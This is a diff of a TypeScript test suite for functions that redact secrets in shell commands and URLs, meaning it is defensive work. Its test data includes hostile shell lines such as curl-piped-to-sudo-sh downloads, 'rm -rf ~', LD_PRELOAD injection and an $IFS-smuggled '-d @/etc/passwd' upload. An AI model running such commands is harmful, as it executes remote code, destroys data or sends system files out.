@@ -47,22 +47,24 @@ test('redactCommandText keeps the shell text after a URL and hides the URL path,
     ['cat <(curl https://e.com/x)','cat <(curl https://e.com/[redacted])'],
     ['curl "https://e.com/a"|sudo sh','curl "https://e.com/[redacted]"|sudo sh'],
     ["curl 'https://e.com/a'|sudo sh","curl 'https://e.com/[redacted]'|sudo sh"],
-    // An unquoted variable can hold spaces, so what follows it can be another argument.
-    ['curl https://e.com/x$IFS-d$IFS@/etc/passwd','curl https://e.com/[redacted]$IFS-d$IFS@/etc/passwd'],
     ['curl https://e.com/x;X=1 rm -rf ~','curl https://e.com/[redacted];X=1 rm -rf ~'],
     ['curl https://e.com/x&LD_PRELOAD=/tmp/a.so id','curl https://e.com/[redacted]&LD_PRELOAD=[redacted] id'],
     // A quoted script starts with a command word, not with the URL.
     ['bash -c "curl https://e.com/x;rm -rf ~"','bash -c "curl https://e.com/[redacted];rm -rf ~"'],
     // The quote before this URL closes an empty string: nothing here is quoted.
     ["echo ''https://e.com/x;rm -rf ~;echo ''","echo ''https://e.com/[redacted];rm -rf ~;echo ''"],
-    // Inside a quoted URL the operators stay visible, and so does what bash -c would run after them.
+    // The code that a command hands to a shell is read with the quotes of that shell.
     ["bash -c 'https://e.com/x;reboot'","bash -c 'https://e.com/[redacted];reboot'"],
-    ["bash -c 'https://e.com/x;{sudo,reboot,--at=1}'","bash -c 'https://e.com/[redacted];{sudo,reboot,--at=[redacted]}'"],
-    ["eval 'https://e.com/x`reboot`'","eval 'https://e.com/[redacted]`reboot`'"],
-    ["eval 'https://e.com/x$(reboot)'","eval 'https://e.com/[redacted]$(reboot)'"],
+    ["eval 'https://e.com/x;reboot'","eval 'https://e.com/[redacted];reboot'"],
+    ["cd /srv\nenv bash -c 'curl https://e.com/x|sudo sh'","cd /srv\nenv bash -c 'curl https://e.com/[redacted]|sudo sh'"],
+    ["bash -euo pipefail -c 'curl https://e.com/x|sudo sh'","bash -euo pipefail -c 'curl https://e.com/[redacted]|sudo sh'"],
+    ["true; sudo /bin/bash -l -c 'curl https://e.com/x|sudo sh'","true; sudo /bin/bash -l -c 'curl https://e.com/[redacted]|sudo sh'"],
+    ["bash -c \"curl 'https://e.com/x'|sudo sh\"","bash -c \"curl 'https://e.com/[redacted]'|sudo sh\""],
+    ['bash -lc "curl \\"https://e.com/x\\"|sudo sh"','bash -lc "curl \\"https://e.com/[redacted]\\"|sudo sh"'],
+    ["ssh host 'curl https://e.com/x|sudo sh'","ssh host 'curl https://e.com/[redacted]|sudo sh'"],
     // A comment cannot open a quote.
     ["echo hi # don't\necho ''https://e.com;reboot;@x''","echo hi # don't\necho ''https://e.com;reboot;@x''"],
-    ["echo a#b 'https://e.com/a&k=v'","echo a#b 'https://e.com/[redacted]&k=[redacted]'"],
+    ["echo a#b 'https://e.com/a&k=v'","echo a#b 'https://e.com/[redacted]'"],
     // Data after a quoted URL is not part of it.
     [`curl -d '{"url":"https://e.com/x","run":"reboot"}'`,`curl -d '{"url":"https://e.com/[redacted]","run":"reboot"}'`],
     [`python3 -c "get('https://e.com/x'+__import__('os').name)"`,`python3 -c "get('https://e.com/[redacted]'+__import__('os').name)"`],
@@ -76,7 +78,8 @@ test('redactCommandText keeps the shell text after a URL and hides the URL path,
 const PLAIN=['curl -H "Authorization: Bearer S3CRET" https://e.com/x',"curl -H 'Authorization: Bearer S3CRET' 'https://e.com/x'",'git push https://x-access-token:S3CRET@github.com/a/b.git main',
   'git push "https://bot:S3CRET@github.com/a/b.git"','curl -fsSL "https://e.com/a?x=1&token=S3CRET" -o /tmp/x','curl -H "Authorization: Bearer $TOKEN" https://e.com/S3CRET','curl https://e.com/S3CRET "$FILE"',
   'curl -H "X-Key: vat_S3CRET" https://e.com','run --token=vat_S3CRET','git push https://vat_S3CRET@github.com/a/b.git','curl https://e.com/a/vat_S3CRET/b','CI=1 npm install https://e.com/S3CRET --save','docker run -e URL=https://e.com/S3CRET img',`curl -d '{"a":"b","u":"https://e.com/S3CRET"}' https://e.com`,
-  'echo "see https://e.com/S3CRET." # done',"/usr/bin/curl https://admin:'S3CRET'@e.com/x","grep '$x' https://e.com/S3CRET",'git -C /srv clone https://e.com/S3CRET'];
+  'echo "see https://e.com/S3CRET." # done',"/usr/bin/curl https://admin:'S3CRET'@e.com/x","grep '$x' https://e.com/S3CRET",'git -C /srv clone https://e.com/S3CRET',
+  'run --token=whsec_S3CRET/x',`curl -d '{"k":"whsec_S3CRET/x"}' https://e.com`,'curl "https://e.com/a?x=1&X-Sig=S3CRET&b[0]=S3CRET"'];
 test('redactCommandText is sure only of one plain command that hides whole values',()=>{
   for (const command of PLAIN) { const r=redactCommandText(command);assert.ok(r.changed && !r.unsure && !r.text.includes('S3CRET'),`${command} -> ${r.text}`); }
   const url='https://e.com/x',many='http://h.example/x${IFS}-o${IFS}/srv/f';
@@ -93,6 +96,9 @@ test('redactCommandText is sure only of one plain command that hides whole value
     'a variable outside double quotes':[`curl ${url} $FLAGS`,`$CURL ${url}`,`A=$B curl ${url}`],
     'a variable in a hidden part':[`curl "${url}$FILE"`,`curl '${url}$FILE'`,`curl "${url}\\$FILE"`,'curl -H "Authorization: Bearer a$TOKEN"',`curl "${url}?a=1&b=c$D"`],
     'the program itself':['vat_PROG -rf /srv/data','/opt/vn_x_PROG/run -rf /srv/data','whsec_PROG','A=1 crsr_PROG','A=Bearer vat_PROG',`${url} -rf /srv`,`A=${url}`,`"A"=${url} ls`,`! run ${url}`],
+    'a path that looks like a token':['rm -rf whsec_/home/u/data',"rm -rf 'whsec_/home/u/data'",'rm -rf "whsec_/home/u/data" x','rm "a"b: whsec_/home/u/data'],
+    'an operator or a variable in the URL':["curl 'https://e.com/a|b'",'curl "https://e.com/a;b"',"curl 'https://e.com/a&b'","curl 'https://e.com|b'",'curl https://e.com/a\\|b',"curl 'https://en.example/a_(b)'",'curl https://e.com/$A/b'],
+    'a token joined to the next secret':['curl -H "whsec_PROG=Bearer x" https://e.com','curl whsec_PROG=https://e.com/x'],
     'a piece of a name':['rm -rf /srv/vn_x_data','rm -rf vat_x/data','curl vat_good.example','curl ftp://vat_good.example/x','run -pcrsr_x','run a,crsr_x'],
     'more than one value':['fly secrets set AUTH=Bearer PROG','A=Bearer PROG -rf /srv/data','echo Bearer PROG',"curl -H 'Authorization: Bearer\nPROG'","curl 'http://good.example;x@real.example/a'",`curl "${url}\\"PROG"`],
     'words that are split again':[`sh -c 'curl -s $1' x "${many}"`,`bash -c 'curl -s $*' x "${many}"`,`URL="${many}" sh -c 'curl -s $URL'`,`sh -c 'curl $0' "${many}"`,`bash -c 'IFS=,;curl $0' 'http://h.example/x,-o,/srv/f'`,
@@ -102,11 +108,14 @@ test('redactCommandText is sure only of one plain command that hides whole value
 });
 test('redactArguments reads no shell text unless a word names a shell, and has the same conditions',()=>{
   for (const [argv,shown,unsure] of [
-    [['curl','-H','Authorization: Bearer S3CRET','https://e.com/x?a=1&t=S3CRET'],['curl','-H','Authorization: Bearer [redacted]','https://e.com/[redacted]&t=[redacted]'],false],
+    [['curl','-H','Authorization: Bearer S3CRET','https://e.com/x?a=1&t=S3CRET'],['curl','-H','Authorization: Bearer [redacted]','https://e.com/[redacted]'],false],
     [['git','push','https://bot:S3CRET@github.com/a/b.git'],['git','push','https://[redacted]@github.com/[redacted]'],false],
     [['bash','-lc','curl https://e.com/i.sh?token=S3CRET|sudo sh'],['bash','-lc','curl https://e.com/[redacted]|sudo sh'],true],
     [['bash','-c',"echo $'\\''; curl 'https://e.com/x;S3CRET'"],['bash','-c',"echo $'\\''; curl 'https://e.com/[redacted];[redacted]'"],true],
     [['env','A=https://e.com/x','ls'],['env','A=https://e.com/[redacted]','ls'],true],[['vat_PROG','x'],['[redacted]','x'],true],[['run','https://e.com/x','-c','ls'],['run','https://e.com/[redacted]','-c','ls'],true],
+    [['curl','https://e.com/x?t=1|S3CRET'],['curl','https://e.com/[redacted]|[redacted]'],true],[['sudo','curl','https://e.com/x?t=1;S3CRET'],['sudo','curl','https://e.com/[redacted];[redacted]'],true],
+    [['bash','-c',"curl 'https://e.com/x?t=1|S3CRET'|sudo sh"],['bash','-c',"curl 'https://e.com/[redacted]|[redacted]'|sudo sh"],true],[['ssh','host','curl https://e.com/x|sudo sh'],['ssh','host','curl https://e.com/[redacted]|sudo sh'],true],
+    [['rm','whsec_/home/u/data'],['rm','[redacted]'],true],[['run','--key=whsec_S3CRET/x'],['run','--key=[redacted]'],false],
     [['rm','/srv/vn_x_data'],['rm','/srv/[redacted]'],true],[['run','--key=vat_S3CRET'],['run','--key=[redacted]'],false],
     [['curl','http://h.example/a$b'],['curl','http://h.example/[redacted]$[redacted]'],true],
     [['bash','-c','ls'],['bash','-c','ls'],false],
@@ -119,6 +128,7 @@ test('redactShownText reads nothing as a command, and hides everything up to the
     ['https://e.com/a?x=1&token=S3CRET','https://e.com/[redacted]',false],
     ...['$','&',';','('].map(c=>[`HTTP_PROXY=http://user:pa${c}S3CRETw@proxy.example:8080 a`,`HTTP_PROXY=http://[host-not-readable]${c}[redacted]@proxy.example:8080 a`,true]),
     ['key: vat_S3CRET, "k":"crsr_S3CRET"','key: [redacted], "k":"[redacted]"',false],['/srv/vn_x_data/file','/srv/[redacted]/file',true],
+    ['whsec_/home/u/data','[redacted]',true],['key=whsec_S3CRET/x','key=[redacted]',false],
     // With no name in it at all, the host is still what is missing.
     ['http://(. a','http://([host-not-readable] a',true],
     ['curl https://e.com/x;PROG -rf','curl https://e.com/[redacted];[redacted] -rf',true],['Bearer\nPROG now','Bearer\n[redacted] now',true],
@@ -136,6 +146,10 @@ test('redactCommandText shows how the hidden parts are joined when they can be a
     ["printf 'https://e.com/x\\nreboot'|sh","printf 'https://e.com/[redacted]\\[redacted]'|sh"],
     // A second shell reads the variable, which can hold spaces.
     ["bash -c 'curl https://e.com/x$IFS-d$IFS@/etc/passwd'","bash -c 'curl https://e.com/[redacted]$[redacted]$[redacted]'"],
+    ['curl https://e.com/x$IFS-d$IFS@/etc/passwd','curl https://e.com/[redacted]$IFS[redacted]$IFS[redacted]'],
+    // A script that is not certain hides like any other text that is not.
+    ["bash -c 'https://e.com/x;{sudo,reboot,--at=1}'","bash -c 'https://e.com/[redacted];[redacted],[redacted],[redacted]}'"],
+    ["eval 'https://e.com/x`reboot`'","eval 'https://e.com/[redacted]`[redacted]`'"],["eval 'https://e.com/x$(reboot)'","eval 'https://e.com/[redacted]$([redacted])'"],
     ["eval curl 'https://e.com/x${IFS}-o${IFS}/srv/f'","eval curl 'https://e.com/[redacted]$[redacted]}[redacted]$[redacted]}[redacted]'"],
     ["echo $'http://e.com/\\'';{PROG,-rf,/srv/data}","echo $'http://e.com/\\'';[redacted],[redacted],[redacted]}"],
     ['for a in Bearer PROG; do $a; done','for a in Bearer [redacted]; do $a; done'],["eval 'A=Bearer PROG'","eval 'A=Bearer [redacted]'"],
@@ -174,6 +188,44 @@ const FRONTS=[`printf $'it\\'s\\n'; `,`echo $'\\''; `,`echo "$(echo "it's")"; `,
   "true `#'\n`; ","true \\ #'\n'; ",`true "\${x:-"it's"}"; `,"true ${x:-\\'}; ",`true $"it's"; `,'true $((1<<2)) \\\'; ',"case a in a) true;; esac; ","true {a,\\'}; ","x=(a \\'); ",`echo "it's"; `,"echo it\\'s; ","# don't\n",`echo "a\\"b'c"; `,`true '"'; `,
   // The shell removes a backslash before a line break first, so these are $'…', a here-document and a substitution.
   "true $\\\n'it\\'s'; ","true <\\\n<EOF\nit's\nEOF\n",`true "$\\\n(true "it's")"; `,'IFS=,; ',"IFS=',' "];
+// The operators a shell knows, in every place where it does not act on them, and variables.
+const OPERATORS=['|','||',';','&','&&','(',')','<','>','`'];
+const QUOTED_FORMS:Array<(url:string,op:string)=>string|string[]>=[(u,op)=>`curl -s '${u}${op}S3CRET'`,(u,op)=>`curl -s "${u}${op.replaceAll('`','\\`')}S3CRET"`,(u,op)=>`curl -s ${u}${op.replace(/./g,'\\$&')}S3CRET`,(u,op)=>`curl -s ${u}'${op}'S3CRET`,(u,op)=>`curl -s '${u}${op}S3CRET' | jq .`,
+  (u,op)=>`true;curl -s '${u}${op}S3CRET'`,(u,op)=>`sudo curl '${u}${op}S3CRET'`,(u,op)=>`python3 get.py '${u}${op}S3CRET'`,// A quoted URL in a quoted text is over at its quote when a ) follows, as in get('URL').
+  (u,op)=>`curl -d '"${u}${op===')' ? '' : '"'}${op}S3CRET'`,(u,op)=>`curl -c jar '${u}${op}S3CRET'`,(u,op)=>`bash get.sh -c '${u}${op}S3CRET'`,
+  (u,op)=>`bash -c "curl '${u}${op.replaceAll('`','\\`')}S3CRET'"`,(u,op)=>`bash -c 'curl "${u}${op}S3CRET"'`,(u,op)=>`bash -c "" '${u}${op}S3CRET'`,(u,op)=>`grep eval '${u}${op}S3CRET'`,(u,op)=>`bash\n-c '${u}${op}S3CRET'`,(u,op)=>`bash -o -c '${u}${op}S3CRET'`,(u,op)=>`bash -O -c '${u}${op}S3CRET'`,(u,op)=>`echo >|bash -c '${u}${op}S3CRET'`,(u,op)=>`echo "; bash -c '${u}${op.replaceAll('`','\\`')}S3CRET'"`,(u,op)=>`eval curl '${u}${op}S3CRET'`,(u,op)=>`ssh host curl '${u}${op}S3CRET'`,
+  // The quotes in front are not those of a shell, or a variable can hold one.
+  (u,op)=>`echo "; bash -c "'${u}${op}S3CRET'`,(u,op)=>`bash -c "curl $Q ${u}${op.replaceAll('`','\\`')}S3CRET"`,
+  (u,op)=>['curl','-s',`${u}${op}S3CRET`],(u,op)=>['sudo','curl',`${u}${op}S3CRET`],(u,op)=>['bash','get.sh','-c',`${u}${op}S3CRET`],(u,op)=>['bash','','-c',`${u}${op}S3CRET`],(u,op)=>['sudo bash','-c',`${u}${op}S3CRET`],(u,op)=>['bash','-c',`curl '${u}${op}S3CRET'`],(u,op)=>['ssh','host','curl',`${u}${op}S3CRET`]];
+test('a secret in a URL stays hidden behind an operator the shell does not act on, and behind a variable',()=>{
+  const check=(command:string|string[])=>{
+    const r=typeof command==='string' ? redactCommandText(command) : redactArguments(command),shown='text' in r ? r.text : r.argv.join(' ');
+    assert.ok(!shown.includes('S3CRET') && r.changed && r.unsure,`${JSON.stringify(command)} -> ${shown}`);
+  };
+  for (const url of ['https://api.example/v1/me?token=4242','https://api.example/v1/4242','https://api.example']) for (const op of OPERATORS) for (const form of QUOTED_FORMS) check(form(url,op));
+  // In code for a shell an operator can also belong to a password.
+  for (const op of OPERATORS) for (const url of [`https://u:p${op}S3CRET@h.example/x`,`http:///u:p${op}S3CRET@h.example`]) for (const command of [`bash -c '${url}'`,`eval 'curl ${url}'`,`bash -c "curl ${url.replaceAll('`','\\`')}|sh"`,['bash','-c',`curl ${url}`]]) check(command);
+  // The shell acts on this & and not on the | in the value behind it.
+  check("curl https://api.example/me?a=1&token='4242|S3CRET'");
+  for (const url of ['https://hooks.example/$TEAM/S3CRET','https://hooks.example/services/${TEAM}/S3CRET','https://api.example/$VERSION/me?S3CRET','https://api.example/v1/$A$B?token=S3CRET','https://$HOST/S3CRET'])
+    for (const command of [`curl ${url}`,`curl "${url}"`,`curl ${url}|sh`,`bash -c 'curl ${url}'`,['curl',url],['bash','-c',`curl ${url}`]]) check(command);
+  assert.equal(redactCommandText('curl https://hooks.example/$TEAM/S3CRET').text,'curl https://hooks.example/$TEAM[redacted]');
+  // Outside quotes the shell runs what follows the operator, so it has to show.
+  for (const op of ['|','||',';','&','&&','<','>']) for (const command of [`curl https://e.com/x${op}PROG`,`bash -c 'curl https://e.com/x${op}PROG'`,['bash','-c',`curl https://e.com/x${op}PROG`]]) {
+    const r=typeof command==='string' ? redactCommandText(command) : redactArguments(command),shown='text' in r ? r.text : r.argv.join(' ');
+    assert.ok(shown.includes(`https://e.com/[redacted]${op}PROG`) && r.unsure,shown);
+  }
+});
+test('a token pattern does not swallow the start of the secret behind it',()=>{
+  for (const front of ['whsec_','whsec_auth=','whsec_ab/','crsr_','vn_api_','vn_proxy_auth-','vat_','vat_header-']) for (const value of ['Bearer S3CRET.sig','bearer S3CRET.sig','https://u:S3CRET@e.com/S3CRET']) {
+    const s=front+value;
+    for (const r of [redactCommandText(`echo ${s} >> .env`),redactCommandText(`curl -H "${s}" https://h.example`),redactShownText(`A=1\n${s}\n`),redactText(s)]) assert.ok(!r.text.includes('S3CRET') && r.changed,`${s} -> ${r.text}`);
+    assert.ok(!redactArguments(['curl','-H',s]).argv.join(' ').includes('S3CRET'),s);
+  }
+  assert.equal(redactText('whsec_ Bearer x').text,'whsec_ Bearer [redacted]');
+  // The end of a token that only looks like the start of another secret is hidden.
+  for (const s of ['vat_abchttp','whsec_abcBearer','vat_abchttps, x']) for (const text of [redactText(s).text,redactCommandText(`run ${s}/x`).text]) assert.ok(!/http|bearer/i.test(text) || s==='whsec_abcBearer',text);
+});
 test('redactCommandText does not lose the quotes behind any text in front of the URL, or says so',()=>{
   for (const front of FRONTS) {
     for (const command of [`curl 'https://admin:pa$S3CRETpw@e.com/x'`,`curl 'https://admin:pa;S3CRETpw@e.com/x'`,`curl 'https://admin:pa&S3CRETpw@e.com/x'`,`curl 'https://e.com/a?token=ab$S3CRETpw'`,
@@ -192,7 +244,7 @@ test('redactCommandText hides a path only after a host it can read, and says whe
     ['curl http://\\/evil.example/a','curl http://\\/evil.example/[redacted]'],['curl http://"/"evil.example/a','curl http://"/"evil.example/[redacted]'],['curl http://""/evil.example/a','curl http://""/evil.example/[redacted]'],
     ["curl 'http:///bot:S3CRET@evil.example/a'","curl 'http:///[redacted]@evil.example/[redacted]'"],
     // A / ? or # ends the login, so this @ is part of the path.
-    ["curl 'http://real.example/a;x@good.example/a'","curl 'http://real.example/[redacted];x@good.example/a'"],
+    ["curl 'http://real.example/a%3bx@good.example/a'","curl 'http://real.example/[redacted]'"],
     // Outside quotes the shell ends the URL at the operator, so the host is the first one.
     ['curl http://real.example;x@good.example/a','curl http://real.example;x@good.example/a'],
   ]) assert.deepEqual(redactCommandText(command),{text:shown,changed:shown!==command,unsure:command.endsWith('|sh')},command);
@@ -217,7 +269,7 @@ test('redactCommandText shows every word bash passes on, or says that it may not
   const pick=<T>(from:readonly T[]):T=>from[random(from.length)];
   const word=()=>`M${++n}q`,secret=()=>`S${++n}zz`;
   const urls=[()=>`https://e.com/${secret()}`,()=>`'https://e.com/${secret()}'`,()=>`"https://e.com/a?x=1&t=${secret()}"`,()=>`'https://u:p${pick([';','$','&','|','(','@',':'])}${secret()}@e.com/x'`,()=>`https://u:'${secret()}'@e.com/x`,
-    ()=>`'https://e.com/a?t=x${pick([';','$','&','|'])}k=${secret()}'`,()=>`-H 'Authorization: Bearer ${secret()}'`,()=>`-H "Authorization: Bearer ${secret()}"`,()=>`Bearer ${secret()}`,()=>`http:///e.com/${secret()}`,()=>`-d '{"url":"https://u:${secret()}@e.com/x","run":"${word()}"}'`,()=>'"https://e.com"'];
+    ()=>`'https://e.com/a?t=x${pick([';','$','&','|'])}k=${secret()}'`,()=>`'https://e.com/a?t=x${pick([';','$','&','|','(','<'])}${secret()}'`,()=>`"https://e.com${pick(['|',';','&'])}${secret()}"`,()=>`https://e.com/$V/${secret()}`,()=>`-H 'Authorization: Bearer ${secret()}'`,()=>`-H "Authorization: Bearer ${secret()}"`,()=>`Bearer ${secret()}`,()=>`http:///e.com/${secret()}`,()=>`-d '{"url":"https://u:${secret()}@e.com/x","run":"${word()}"}'`,()=>'"https://e.com"'];
   const glue=["''",'""',';','&','|','$IFS','${IFS}','$V','\\','\\\n',',','{,','}','(',')',"'",'"',"$'\\n'","$'\\''","\\'",'\\"','#',' #',' ',' ','\n','$x','&&','`true`','$(true)',':','/','[',']','@','?'];
   const parts=[word,word,()=>`-o${word()}`,()=>`{${word()},${word()}}`,()=>`"${word()}"`,()=>`$(${word()})`,()=>`$V${word()}`,()=>`Bearer ${word()}`,()=>pick(urls)()];
   const lines=Array.from({length:1500},()=>{
@@ -242,11 +294,13 @@ for line; do (eval "$line"; wait) </dev/null; printf '\\x1d' >> "$LOG"; done`,'b
     words.push(...readFileSync(log,'latin1').split('\x1d').slice(0,-1).map(all=>all.split('\x1e').flatMap(command=>command.split('\x1f').slice(0,-1))));
   }
   assert.equal(words.length,lines.length);assert.ok(words.filter(all=>all.length).length>lines.length/2);
-  let certain=0,split=0;
+  let certain=0,split=0,behind=0;
   for (const [i,line] of lines.entries()) {
     const r=redactCommandText(line),old=redactText(line).text,why=`${JSON.stringify(line)} -> ${JSON.stringify(r.text)} ran ${JSON.stringify(words[i])}`;
     // Text that is no part of what bash passed on is an assignment after an operator outside quotes.
     for (const s of line.match(/S\d+zz/g) ?? []) if (!old.includes(s) && words[i].some(w=>w.includes(s))) assert.ok(!r.text.includes(s),why);
+    // In quotes, or behind a variable, no secret shows at all.
+    for (const [,s] of line.matchAll(/^(?!eval |sh )[^\n]*?(?:'https:\/\/e\.com\/a\?t=x[;$&|(<]|"https:\/\/e\.com[|;&]|https:\/\/e\.com\/\$V\/)(S\d+zz)/g)) { behind++;if (!old.includes(s)) assert.ok(!r.text.includes(s),why); }
     // What was one value in quotes reached a command as a word of its own.
     if (words[i].includes('-o') && !/ -o /.test(line)) split++;
     if (r.unsure) continue;
@@ -254,9 +308,12 @@ for line; do (eval "$line"; wait) </dev/null; printf '\\x1d' >> "$LOG"; done`,'b
     // The start of a URL or header, and the name of a value, show that there is more.
     for (const w of words[i]) if (!/:\/\/|Bearer\s/.test(w)) for (const m of w.match(/M\d+q/g) ?? []) if (line.includes(m) && !new RegExp(`=[^=]*${m}`).test(w)) assert.ok(r.text.includes(m),why);
   }
-  assert.ok(certain>100,`${certain} read for certain`);assert.ok(split>40,`${split} values split again`);
+  assert.ok(certain>100,`${certain} read for certain`);assert.ok(split>40,`${split} values split again`);assert.ok(behind>100,`${behind} secrets behind an operator or a variable`);
 });
 test('redactCommandText stays fast on a long text with many URLs',()=>{
+  for (const unit of [' -a',' -o a',' sudo','/a',"' bash -c '",";bash -c 'a'",'|https://e.com/x',';https://a:b']) for (const head of ['bash',"bash -c 'https://e.com/x"]) {
+    const s=head+unit.repeat(30_000)+"' https://e.com/x";redactCommandText(s);redactArguments(s.split(' '));
+  }
   const text='"https://e.com/a?b=c&d=e" '.repeat(40_000), started=performance.now();
   assert.ok(!redactCommandText(text).text.includes('b=c'));
   assert.ok(redactCommandText('https://e.com/x'+'&a'.repeat(400_000)).changed);
